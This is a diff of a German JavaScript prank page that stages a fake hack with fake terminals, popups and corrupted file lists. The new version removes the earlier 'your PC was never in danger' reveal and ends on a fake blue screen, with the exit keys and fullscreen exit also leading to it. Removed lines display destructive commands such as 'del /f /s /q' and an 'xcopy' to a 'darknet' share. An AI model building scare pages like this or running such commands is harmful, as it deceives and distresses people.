+    [52000, 'Kritischer Fehler', 'Der Computer muss neu gestartet werden. Nicht gespeicherte Daten gehen verloren.', 44, 36, 'err'],
+  ];
+  async function popupTrack(t0, phaseEnd) {
+    for (const [t, ti, m, x, y, k] of POPUPS) {
+      const target = t0 + t; while (Date.now() < target) { if (aborted) throw 'abort'; await sleep(60); }
+      if (Date.now() > phaseEnd) return;
+      popup(ti, m, x, y, k);
+      if (t > 30000) { const ic = $('ic' + Math.floor(rnd(0, 6))); if (ic) ic.style.visibility = 'hidden'; }
+      if (t > 40000) tabsEl.querySelectorAll('.tab').forEach(x2 => { x2.classList.add('bad'); x2.textContent = corrupt(x2.textContent); });
+    }
   }
-  function print(text, cls) { const d = document.createElement('div'); d.textContent = text; if (cls) d.className = cls; out.appendChild(d); while (out.children.length > 40) out.removeChild(out.firstChild); }
-  async function progress(label, steps = 12, delay = 90) {
-    for (let i = 0; i <= steps; i++) { print(`${label} [${'#'.repeat(i)}${'.'.repeat(steps - i)}] ${Math.round(i / steps * 100)}%`, 'dim'); await wait(delay); }
+
+  function fillList(container, title) {
+    container.textContent = '';
+    const h = document.createElement('h2'); h.textContent = title; container.appendChild(h);
+    FILES.forEach(([n, s]) => { const r = document.createElement('div'); r.className = 'row'; const a = document.createElement('span'); a.textContent = n; const b = document.createElement('span'); b.textContent = s; r.append(a, b); container.appendChild(r); });
+  }
+  async function corruptRows(container) {
+    for (const r of [...container.querySelectorAll('.row')]) if (Math.random() < .8) { r.classList.add('bad'); r.firstChild.textContent = corrupt(r.firstChild.textContent); r.lastChild.textContent = 'BESCHÄDIGT'; await wait(220); }
+  }
+
+  /* ---- Ablauf ---- */
+  let temp = [];
+  function reset() {
+    ['wfiles','browser'].forEach(id => $(id).classList.remove('open'));
+    tabsEl.textContent = ''; page.textContent = ''; $('wfbody').textContent = ''; tasks.textContent = '';
+    temp.forEach(w => w.remove()); temp = [];
+    document.querySelectorAll('.popup').forEach(p => p.remove());
+    desktop.classList.remove('glitch'); $('black').style.display = 'none'; $('bsod').style.display = 'none'; bsodOn = false; bsodSkip = false;
+    buildIcons();
   }
 
   async function scenario() {
     reset();
-
-    // STUFE 1: täuschend normal – ruhiger Desktop, dann öffnet sich alles "von allein"
     await wait(3000);
-    await selectIcon(1);
-    openWin('wfiles', 'Dokumente'); fillList($('wfbody'), 'Dokumente'); await wait(1800);
-    await selectIcon(4);
-    openWin('browser', 'Browser');
-    addTab(TABS[0]); fillList(page, TABS[0]); await wait(1400);
-    for (let i = 1; i < TABS.length; i++) {
-      const t = addTab(TABS[i]); url.textContent = 'https://dokumente.local/' + TABS[i].toLowerCase().replace(/\s+/g, '-'); fillList(page, TABS[i]);
-      await wait(1000); if (i > 2) t.classList.add('bad');
-    }
-    popup('Warnung !', 'Dein Computer wurde von einem Virus infiziert.', 30, 22, 'OK');
-    await wait(2200);
-    openWin('term', 'Eingabeaufforderung', true);
-    await type('breach.exe --target localhost --all');
-    print('[+] Verbindung aufgebaut'); print('[+] Rechte erweitert: SYSTEM', 'err'); await wait(500);
-    await type('dir Dokumente');
-    FILES.slice(0, 5).forEach(([n, sz]) => print('05.12.2026  10:14  ' + sz.padStart(8) + '  ' + n)); await wait(600);
-    await type('del /f /s /q Dokumente\\*');
-    await progress('Bewerbung_final.docx', 10, 70); print('-> beschädigt', 'err');
-    $('desktop').classList.add('glitch');
-    await corruptRows($('wfbody'));
-    popup('Fehler', 'Mehrere Dokumente sind nicht mehr lesbar.', 52, 12, 'OK');
-    await wait(1200);
+    await selectIcon(1); openWin($('wfiles'), 'Dokumente'); fillList($('wfbody'), 'Dokumente'); await wait(1400);
+    await selectIcon(4); openWin($('browser'), 'Browser');
+    for (let i = 0; i < TABS.length; i++) { addTab(TABS[i]); url.textContent = 'https://dokumente.local/' + TABS[i].toLowerCase().replace(/\s+/g, '-'); fillList(page, TABS[i]); await wait(900); }
 
-    // STUFE 2: es wird komisch
-    await type('xcopy Fotos \\\\darknet\\beute /s');
-    for (let i = 0; i <= 10; i++) { print('Upload Fotos ' + i * 10 + '%', 'dim'); await wait(100); }
-    print('Upload Fotos 110%', 'dim'); await wait(200); print('Upload Fotos 4711%', 'err');
-    print('[!] Hinweis: Der Fortschrittsbalken ist verwirrt', 'err'); await wait(800);
-    setIconLabel(0, 'Papierkorb (voll mit Montag)'); setIconLabel(2, 'Fotos von Gerd');
-    popup('Warnung !', 'Dein WLAN wurde von einem Pinguin übernommen.', 22, 44, 'Pinguin höflich bitten');
-    await type('type geheimnisse.txt');
-    ['Administrator: ********', 'omas_apfelkuchen_rezept: 70% Zimt', 'gerd_alter: "geheim"', 'passwort1 (ernsthaft?)'].forEach(l => print(l)); await wait(900);
-    await type('rd /s /q montag');
-    print('Verzeichnis montag gelöscht ... erfolgreich (endlich)', 'err'); await wait(900);
-    popup('Hacker-Hotline', 'Bitte warten. Ihre Wartezeit beträgt: 3 Wochen. Wartemusik: Blockflöte.', 58, 52, 'Weiter warten');
-    setIconLabel(3, 'Downloads (Pinguin liest mit)');
-    await type('make-sandwich.exe');
-    print('Zugriff verweigert. Hacker hat Hunger.', 'err'); await wait(900);
-    await type('encrypt.exe --target deine_zweifel');
-    await progress('Verschlüssele Zweifel', 8, 110); print('Zweifel jetzt in 4 K, leider unlesbar', 'err'); await wait(900);
-
-    // STUFE 3: völlig absurd
-    $('doom').style.display = 'grid';
-    const steps = [
-      ['⚠ SYSTEM KOMPROMITTIERT', 'Dieser Computer wurde übernommen.', '12 %', '00:30'],
-      ['⚠ SYSTEM KOMPROMITTIERT', 'Dateien werden unwiederbringlich gelöscht.', '31 %', '00:27'],
-      ['⚠ SYSTEM KOMPROMITTIERT', 'Letzte Warnung.', '58 %', '00:24'],
-      ['⚠ SYSTEM LEICHT VERÄRGERT', 'Dieser Computer wurde übernommen. Ein bisschen.', '101 %', '00:21'],
-      ['⚠ SYSTEM MÄSSIG KOMPROMITTIERT', 'Dein Kühlschrank wurde bereits informiert.', '250 %', '00:18'],
-      ['⚠ BITTE NICHT PANIKEN', 'Wir löschen nur Dinge, die du eh nie benutzt hast. Zum Beispiel: Montag.', '999 %', '00:15'],
-      ['⚠ ACHTUNG: HACKER MACHT PAUSE', 'Dein Toaster hat die Verhandlungen übernommen.', '4711 %', '00:12'],
-      ['⚠ FAST GEHACKT', 'Wir bräuchten nur noch dein Einverständnis (nicht wirklich).', '9001 %', '00:09'],
-      ['⚠ ERROR 418', 'Ich bin eine Teekanne.', 'Teekanne %', '00:03'],
-      ['⚠ ÜBERRASCHUNG', 'Dein PC war nie in Gefahr. 🎉', '0 %', '00:00'],
+    const t0 = Date.now(), phaseEnd = t0 + 56000;
+    const T = [
+      makeTerm('Administrator: Eingabeaufforderung', 'g', 13, 10, 38, 36),
+      makeTerm('Administrator: Eingabeaufforderung - exfil', 'c', 47, 14, 38, 34),
+      makeTerm('Administrator: Eingabeaufforderung - cleanup', 'r', 20, 42, 38, 36),
+      makeTerm('Administrator: Eingabeaufforderung - corrupt', 'y', 52, 40, 38, 36),
     ];
-    for (let i = 0; i < steps.length; i++) {
-      const [t, m, pc, c] = steps[i];
-      $('dT').textContent = t; $('dM').textContent = m; $('pct').textContent = pc; $('count').textContent = c;
-      $('fill').style.width = Math.min(100, parseFloat(pc) || 100) + '%';
-      await wait(i < 4 ? 1400 : 2200);
-    }
-    return finish();
+    T.forEach((t, i) => { t.prompt = i === 0 ? 'C:\\Windows\\System32>' : 'C:\\Windows\\System32>'; temp.push(t.win); });
+    const corruptor = (async () => { await wait(26000); desktop.classList.add('glitch'); await corruptRows($('wfbody')); })();
+    await Promise.all([
+      popupTrack(t0, phaseEnd),
+      runTerm(T[0], 1500, HACK, phaseEnd),
+      runTerm(T[1], 9000, UPLOAD, phaseEnd),
+      runTerm(T[2], 17000, DELETE, phaseEnd),
+      runTerm(T[3], 24000, CORRUPT, phaseEnd),
+      corruptor,
+    ].map(p => p.catch(e => { if (e === 'abort') throw e; })));
+    while (Date.now() < phaseEnd) await wait(100);
+
+    // Bildschirm friert ein, wird schwarz, dann Blue Screen
+    desktop.classList.add('glitch'); await wait(1500);
+    $('black').style.display = 'block'; await wait(1800);
+    return showBsod(true);
+  }
+  function addTab(name) {
+    tabsEl.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+    const t = document.createElement('div'); t.className = 'tab active'; t.textContent = name; tabsEl.appendChild(t); return t;
   }
 
-  function finish() {
-    aborted = true; running = false;
-    $('doom').style.display = 'none'; $('reveal').style.display = 'flex';
-    if (document.fullscreenElement) document.exitFullscreen().catch(() => {});
+  /* ---- Blue Screen ---- */
+  function drawQr() {
+    const c = $('qr'), g = c.getContext('2d'), n = 29; g.fillStyle = '#fff'; g.fillRect(0, 0, n, n); g.fillStyle = '#0078d7';
+    const finder = (x, y) => { g.fillRect(x, y, 7, 7); g.fillStyle = '#fff'; g.fillRect(x + 1, y + 1, 5, 5); g.fillStyle = '#0078d7'; g.fillRect(x + 2, y + 2, 3, 3); };
+    finder(0, 0); finder(n - 7, 0); finder(0, n - 7);
+    for (let y = 0; y < n; y++) for (let x = 0; x < n; x++) {
+      const inF = (x < 8 && y < 8) || (x > n - 9 && y < 8) || (x < 8 && y > n - 9);
+      if (!inF && Math.random() < .5) g.fillRect(x, y, 1, 1);
+    }
+  }
+  async function showBsod(animate) {
+    aborted = true; running = false; bsodOn = true;
+    $('black').style.display = 'none'; desktop.classList.remove('glitch');
+    drawQr(); $('bsod').style.display = 'block';
+    if (document.fullscreenElement && !animate) {/* bleibt im Vollbild */}
+    let p = animate ? 0 : 100; $('bpct').textContent = p;
+    while (p < 100 && !bsodSkip) {
+      await sleep(rnd(180, 650)); if (Math.random() < .08) await sleep(1400);
+      p = Math.min(100, p + Math.round(rnd(1, 6))); $('bpct').textContent = p;
+    }
+    $('bpct').textContent = 100;
   }
 
   async function start() {
-    aborted = true; await sleep(60);            // evtl. laufenden Durchlauf sauber beenden
-    aborted = false; running = true; const my = ++runId;
+    aborted = true; await sleep(80); aborted = false; running = true; bsodOn = false; bsodSkip = false;
     try { await scenario(); } catch (e) { if (e !== 'abort') throw e; }
   }
 
-  /* Vollbild geht nur nach Klick/Taste (Browser-Regel) -> beim ersten Mal versuchen */
+  function jumpToBsod() { if (!running) return; bsodSkip = true; showBsod(false); }
+
   function tryFullscreen() { if (fsTried || !running) return; fsTried = true; document.documentElement.requestFullscreen().catch(() => {}); }
-  addEventListener('pointerdown', tryFullscreen);
+  addEventListener('pointerdown', () => { if (bsodOn) { if (document.fullscreenElement) document.exitFullscreen().catch(() => {}); return; } tryFullscreen(); });
   addEventListener('keydown', e => {
-    if (running && (e.key === 'Escape' || e.key.toLowerCase() === 'q')) { finish(); return; }
+    const k = e.key.toLowerCase();
+    if (bsodOn) { if (k === 'r') { fsTried = false; start(); } else if (document.fullscreenElement) document.exitFullscreen().catch(() => {}); return; }
+    if (running && (e.key === 'Escape' || k === 'q')) { jumpToBsod(); return; }
     tryFullscreen();
   });
-  document.addEventListener('fullscreenchange', () => { if (!document.fullscreenElement && running) finish(); });
-
-  $('again').addEventListener('click', () => { fsTried = false; start(); });
-  $('close').addEventListener('click', () => { $('reveal').style.display = 'none'; });
+  document.addEventListener('fullscreenchange', () => { if (!document.fullscreenElement && running) jumpToBsod(); });
 
   start();   // startet automatisch beim Öffnen
 })();
